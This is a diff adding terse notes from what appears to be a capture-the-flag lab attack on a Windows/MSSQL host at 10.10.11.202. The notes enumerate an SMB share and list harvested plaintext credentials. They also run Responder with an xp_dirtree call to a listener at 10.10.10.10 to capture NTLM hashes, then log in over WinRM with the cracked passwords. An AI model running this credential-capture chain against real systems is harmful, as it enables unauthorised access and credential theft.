@@ -1,0 +1,12 @@
+$ smbclient -L //10.10.11.202/Public
+\> get "SQL Server Producers.pdf"
+
+--> PublicUser:GuestUserCanWrite1
+$ responder -I tun0 -wPv
+$ mssqlclient -port 1433 PublicUser:GuestUserCanWrite1@10.10.11.202
+SQL> EXEC xp_dirtree '\\10.10.10.10\\test'
+
+$ evil-winrm -i 10.10.11.202 -u sql_svc -p REGGIE1234ronnie
+
+user: Ryan.Cooper
+pass: NuclearMosquito3
